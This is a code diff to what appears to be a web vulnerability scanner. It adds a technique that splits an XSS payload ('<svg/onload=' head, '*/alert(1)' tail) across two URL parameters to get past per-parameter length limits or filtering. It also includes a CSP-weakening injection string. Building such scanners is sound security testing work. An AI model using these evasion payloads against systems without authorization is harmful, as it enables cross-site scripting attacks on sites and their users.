@@ -1175,6 +1175,45 @@ def _pair_mode(client, url, cands):
     return None
 
 
+SPLIT_MAX = 4
+
+
+def _split_pair(client, url, names):
+    names = list(names)[:2]
+    if len(names) < 2:
+        return None
+    sent = 0
+    for q in ("'", '"'):
+        head = "<svg/onload=%s/*" % q
+        tail = "*/alert(1)%s>" % q
+        land = re.compile(re.escape(head) + r"(?:(?!\*/)[^%s]){0,400}?" % q + re.escape(tail))
+        for a, b in ((names[0], names[1]), (names[1], names[0])):
+            if sent >= SPLIT_MAX or _STOP.is_set():
+                return None
+            sent += 1
+            base = params.set_param(url, a, head)
+            try:
+                r = client.get(params.set_param(base, b, tail))
+            except Exception:
+                r = None
+            if r is None or _is_block(r):
+                continue
+            try:
+                body = r.text or ""
+            except Exception:
+                continue
+            if land.search(body):
+                f = _finding("GET", base, b, _synthetic_refs(["html"]),
+                             {c: True for c in "<>/" + q}, [tail], r.status_code, body, tail)
+                f["how"] = "pair-split"
+                f["companion"] = {a: head}
+                f["note"] = ("iki parametre birlikte: degerler tek basina yuk tasiyamiyor "
+                             "(kisaltiliyor ya da suzuluyor); etiket %s icinde aciliyor, aradaki "
+                             "metin JS yorumuna aliniyor, %s kapatip calistiriyor" % (a, b))
+                return f
+    return None
+
+
 CSP_INJECT = (";script-src 'unsafe-inline' 'unsafe-eval' * data: blob:"
               ";script-src-elem 'unsafe-inline' * data: blob:"
               ";script-src-attr 'unsafe-inline'")
@@ -2019,6 +2058,7 @@ def scan_url(client, url, payloads_list=None, blind=None, evade=False, recall=Fa
     findings = []
     blind_sent = []
     pair_cands = []
+    split_cands = []
     side = {"seen": set(), "hdr": [], "hop": {}, "ctype": None, "ctgate": []}
     for name in params.injectable(url):
         if only is not None and name not in only:
@@ -2088,6 +2128,10 @@ def scan_url(client, url, payloads_list=None, blind=None, evade=False, recall=Fa
             if sf is not None and (f is None or not _weak(sf)):
                 f = sf
         f = _drop_finding(f, pr, "GET", url, name, mk, send)
+        if pr is not None and pr.get("mode") == "normal" and "html" in (
+                pr.get("contexts") or ()) and (pr.get("char_map") or {}).get("<") \
+                and not (f is not None and f.get("working_payloads")):
+            split_cands.append(name)
         if f is not None:
             findings.append(f)
         elif hpp:
@@ -2124,6 +2168,13 @@ def scan_url(client, url, payloads_list=None, blind=None, evade=False, recall=Fa
                                          orig_blocked))
     if len(pair_cands) >= 2 and not recall:
         f = _pair_mode(client, url, pair_cands[:3])
+        if f is not None:
+            drop = (f["param"],) + tuple(f["companion"])
+            findings = [x for x in findings if x.get("working_payloads")
+                        or x.get("param") not in drop]
+            findings.append(f)
+    if len(split_cands) >= 2 and only is None and not recall:
+        f = _split_pair(client, url, split_cands)
         if f is not None:
             drop = (f["param"],) + tuple(f["companion"])
             findings = [x for x in findings if x.get("working_payloads")
